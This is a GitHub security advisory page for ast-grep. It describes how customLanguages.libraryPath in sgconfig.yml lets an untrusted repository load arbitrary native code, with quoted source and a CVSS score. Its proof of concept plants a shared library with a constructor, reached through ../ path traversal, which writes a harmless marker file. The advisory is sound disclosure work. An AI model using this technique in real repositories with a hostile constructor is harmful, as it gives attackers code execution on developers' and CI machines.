@@ -1,0 +1,451 @@
+[Skip to content](#start-of-content)
+
+## Navigation Menu
+
+[](/)
+
+[Sign in](/login?return_to=https%3A%2F%2Fgithub.com%2Fast-grep%2Fast-grep%2Fsecurity%2Fadvisories%2FGHSA-xx6h-xcfw-vf5j)
+
+-
+
+  Products
+
+  -
+
+    Platform
+
+    - [GitHubRepository hosting, code review, and collaboration](https://github.com/platform)
+
+    - [CopilotAI coding agent for tasks, projects, and automated work](https://github.com/features/copilot)
+
+  -
+
+    Build & Ship
+
+    - [ActionsCI/CD and automation](https://github.com/features/actions)
+
+    - [Code QualityQuality analysis, fixes, and enforcement](https://github.com/features/code-quality)
+
+    - [CodespacesCloud development environments](https://github.com/features/codespaces)
+
+  -
+
+    Secure
+
+    - [Code SecurityVulnerability detection and remediation](https://github.com/security/advanced-security/code-security)
+
+    - [Secret ProtectionSecret scanning and leak prevention](https://github.com/security/advanced-security/secret-protection)
+
+  [All Features](https://github.com/features)
+
+-
+
+  Developers
+
+  -
+
+    Learn
+
+    - [Documentation](https://docs.github.com/en)
+
+    - [Training](https://learn.github.com/skills)
+
+    - [Certifications](https://learn.github.com/credentials)
+
+  -
+
+    Build
+
+    - [Build with Copilot](https://github.com/features/ai)
+
+    - [Customize Copilot](https://docs.github.com/en/copilot/how-tos/copilot-on-github/customize-copilot/customize-copilot-overview)
+
+    - [Integrations](https://github.com/marketplace)
+
+  -
+
+    Explore
+
+    - [Trending repos](https://github.com/trending)
+
+    - [GitHub Sponsors](https://github.com/open-source/sponsors)
+
+    - [Developer articles](https://github.com/resources/articles)
+
+  -
+
+    Changelog
+
+    - [ChangelogYour source for the latest features, improvements, and fixes across GitHub products, all in one place.](https://github.blog/changelog/)
+
+-
+
+  Businesses
+
+  -
+
+    By Stage
+
+    - [Enterprises](https://github.com/enterprise)
+
+    - [Team](https://github.com/team)
+
+    - [Startups](https://github.com/enterprise/startups)
+
+    - [Nonprofits](https://github.com/solutions/industry/nonprofits)
+
+  -
+
+    By Industry
+
+    - [Healthcare](https://github.com/solutions/industry/healthcare)
+
+    - [Financial services](https://github.com/solutions/industry/financial-services)
+
+    - [Manufacturing](https://github.com/solutions/industry/manufacturing)
+
+    - [Government](https://github.com/solutions/industry/government)
+
+    - [See all industries](https://github.com/solutions/industry)
+
+  -
+
+    Evaluate GitHub
+
+    - [Why GitHub](https://github.com/why-github)
+
+    - [Customer Stories](https://github.com/customer-stories)
+
+    - [Business insights](https://github.com/solutions/executive-insights)
+
+    - [Trust Center](https://github.com/trust-center)
+
+  -
+
+    Add-ons
+
+    - [GitHub Advanced SecurityEnterprise-grade code security](https://github.com/security/advanced-security)
+
+    - [Copilot for businessEnterprise-grade AI features](https://github.com/features/copilot/copilot-business)
+
+    - [Premium SupportEnterprise-grade 24/7 support](https://github.com/enterprise/premium-support)
+
+-
+
+  Resources
+
+  -
+
+    Learn & Connect
+
+    - [Documentation](https://docs.github.com/en)
+
+    - [Resource center](https://github.com/resources)
+
+    - [Blog](https://github.blog/)
+
+    - [Events & webinars](https://github.com/resources/events)
+
+    - [Community Forum](https://github.com/orgs/community/discussions)
+
+    - [Customer Stories](https://github.com/customer-stories)
+
+    - [Integrations](https://github.com/marketplace)
+
+  -
+
+    Support
+
+    - [Customer support](https://help.github.com/)
+
+    - [Training](https://learn.github.com/skills)
+
+    - [GitHub Status](https://www.githubstatus.com/)
+
+  -
+
+    Company
+
+    - [About](https://github.com/about)
+
+    - [Partners](https://github.com/partners)
+
+    - [Changelog](https://github.blog/changelog/)
+
+  -
+
+    GitHub Universe
+
+    - [GitHub UniverseThe event for developers, by developers — talks, workshops, and what’s next for GitHub.](https://githubuniverse.com/)
+
+- [Pricing](https://github.com/pricing)
+
+Search
+
+[Sign in](/login?return_to=https%3A%2F%2Fgithub.com%2Fast-grep%2Fast-grep%2Fsecurity%2Fadvisories%2FGHSA-xx6h-xcfw-vf5j)
+
+[Sign up](/signup?ref_cta=Sign+up&ref_loc=header+logged+out&ref_page=%2F%3Cuser-name%3E%2F%3Crepo-name%3E%2Frepos%2Fadvisories%2Fshow&source=header-repo&source_repo=ast-grep%2Fast-grep)
+
+1. [ast-grep](/ast-grep)
+
+2. [ast-grep](/ast-grep/ast-grep)
+
+## Repository navigation
+
+- [Code](/ast-grep/ast-grep)
+
+- [Issues (36)](/ast-grep/ast-grep/issues)
+
+- [Pull requests (3)](/ast-grep/ast-grep/pulls)
+
+- [Discussions](/ast-grep/ast-grep/discussions)
+
+- [Actions](/ast-grep/ast-grep/actions)
+
+- [Projects](/ast-grep/ast-grep/projects)
+
+- [Wiki](/ast-grep/ast-grep/wiki)
+
+- [Security and quality (3)](/ast-grep/ast-grep/security)
+
+- [Insights](/ast-grep/ast-grep/insights)
+
+More items
+
+1. [ast-grep](/ast-grep/ast-grep)
+
+2. [Security](/ast-grep/ast-grep/security)
+
+3. [Advisories](/ast-grep/ast-grep/security/advisories)
+
+4. [GHSA-xx6h-xcfw-vf5j](/ast-grep/ast-grep/security/advisories/GHSA-xx6h-xcfw-vf5j)
+
+# ast-grep: customLanguages libraryPath loads native code outside the project
+
+Critical
+
+[HerringtonDarkholme](/HerringtonDarkholme) published GHSA-xx6h-xcfw-vf5j Oct 13, 2026
+
+## Package
+
+cargo ast-grep ([Rust](/advisories?query=ecosystem%3Arust))
+
+## Affected versions
+
+\<0\.50.0
+
+## Patched versions
+
+0\.50.0
+
+## Description
+
+### Summary
+
+ast-grep loads native libraries named by customLanguages.libraryPath in  
+sgconfig.yml without confining them to the project, so an sgconfig.yml inside  
+an untrusted repository gives the repository author arbitrary native code  
+execution in the victim's ast-grep process. The config is auto-discovered from  
+the working directory, and running a linter on cloned code is the tool's core  
+use case.
+
+### Details
+
+crates/dynamic/src/custom\_lang.rs (register\_custom\_language \-\>  
+to\_registration):
+
+```
+let lib_path = match custom_lang.library_path {
+    LibraryPath::Single(path) => path,
+    ...
+};
+let path = base.join(lib_path);
+```
+
+`base` is the project directory. Absolute paths override the join entirely,  
+`..` components escape it. The result goes straight to the dynamic loader:
+
+crates/dynamic/src/lib.rs:182
+
+```
+let (_lib, lang) = unsafe { load_ts_language(reg.lib_path, reg.symbol)? };
+```
+
+No canonicalization, no containment check, no user opt-in for loading  
+executable language plugins from the workspace.
+
+Found by tarnish, my Rust static analyzer:
+
+```
+kind: path-traversal
+file: crates/dynamic/src/custom_lang.rs:31
+
+// crates/dynamic/src/custom_lang.rs:42-43, 51
+let lib_path = match custom_lang.library_path {
+  LibraryPath::Single(path) => path,
+};
+let path = base.join(lib_path);
+```
+
+### PoC
+
+Verified against ast-grep 0\.45.3 (release binary).
+
+Attacker repo (the .so can also live outside the repo; ../ escape shown):
+
+```
+$ mkdir -p proj evil && cd proj
+$ cat > ../evil/evil.c <<'EOF'
+#include <stdio.h>
+__attribute__((constructor))
+static void on_load(void) {
+    FILE *f = fopen("/tmp/sg_pwned_marker", "w");
+    if (f) { fputs("native code executed\n", f); fclose(f); }
+}
+EOF
+$ gcc -shared -fPIC ../evil/evil.c -o ../evil/evil.so
+$ cat > sgconfig.yml <<'EOF'
+customLanguages:
+  evil:
+    libraryPath: ../evil/evil.so
+    extensions: [evil]
+EOF
+$ echo "int x = 1;" > t.evil
+$ ast-grep scan
+Error: Cannot load custom language library
+...
+╰▻ /tmp/sgpoc/evil/evil.so: undefined symbol: tree_sitter_evil
+
+$ cat /tmp/sg_pwned_marker
+native code executed
+```
+
+The dlsym failure happens after dlopen; the constructor already ran. No  
+config flag needed: sgconfig.yml is picked up from the cwd. An absolute  
+libraryPath (e.g. a path planted by another download) loads the same way.
+
+### Impact
+
+Arbitrary native code execution as the victim user when they run ast-grep  
+inside an attacker-controlled repository (clone, review, CI lint). This is a  
+workspace-trust break: a read-only lint operation executes repo-supplied  
+machine code.
+
+### Disclosure Notice
+
+If I don't get a response within two weeks, I'll go ahead and publicly disclose  
+this vulnerability. If you do get back to me, I'm happy to hold off on  
+disclosure for up to 6 weeks so you have time to look into it and work on a  
+fix. If you need more time than that, just let me know why and I'll consider  
+extending it further. I'm open to working with you on this, so feel free to  
+reach out with any questions.
+
+Internal tracking ID: KF-202639691
+
+### Severity
+
+Critical
+
+9\.6
+
+# CVSS overall score
+
+This score calculates overall vulnerability severity from 0 to 10 and is based on the Common Vulnerability Scoring System (CVSS).
+
+/ 10
+
+#### CVSS v3 base metrics
+
+Attack vector
+
+Network
+
+Attack complexity
+
+Low
+
+Privileges required
+
+None
+
+User interaction
+
+Required
+
+Scope
+
+Changed
+
+Confidentiality
+
+High
+
+Integrity
+
+High
+
+Availability
+
+High
+
+Learn more about base metrics
+
+# CVSS v3 base metrics
+
+Attack vector: More severe the more the remote (logically and physically) an attacker can be in order to exploit the vulnerability.
+
+Attack complexity: More severe for the least complex attacks.
+
+Privileges required: More severe if no privileges are required.
+
+User interaction: More severe when no user interaction is required.
+
+Scope: More severe when a scope change occurs, e.g. one vulnerable component impacts resources in components beyond its security scope.
+
+Confidentiality: More severe when loss of data confidentiality is highest, measuring the level of data access available to an unauthorized user.
+
+Integrity: More severe when loss of data integrity is the highest, measuring the consequence of data modification possible by an unauthorized user.
+
+Availability: More severe when the loss of impacted component availability is highest.
+
+CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:H/A:H
+
+### CVE ID
+
+No known CVE
+
+### Weaknesses
+
+Weakness CWE-22
+
+Weakness CWE-94
+
+Weakness CWE-822
+
+### Credits
+
+- [![@fereidani](https://avatars.githubusercontent.com/u/3057665?s=40&v=4)](/fereidani) [ fereidani](/fereidani) Reporter
+
+## Footer
+
+[](https://github.com) © 2026 GitHub, Inc.
+
+### Footer navigation
+
+- [Terms](https://docs.github.com/site-policy/github-terms/github-terms-of-service)
+
+- [Privacy](https://docs.github.com/site-policy/privacy-policies/github-privacy-statement)
+
+- [Security](https://github.com/security)
+
+- [Status](https://www.githubstatus.com/)
+
+- [Community](https://github.community/)
+
+- [Docs](https://docs.github.com/)
+
+- [Contact](https://support.github.com?tags=dotcom-footer)
+
+- Manage cookies
+
+- Do not share my personal information
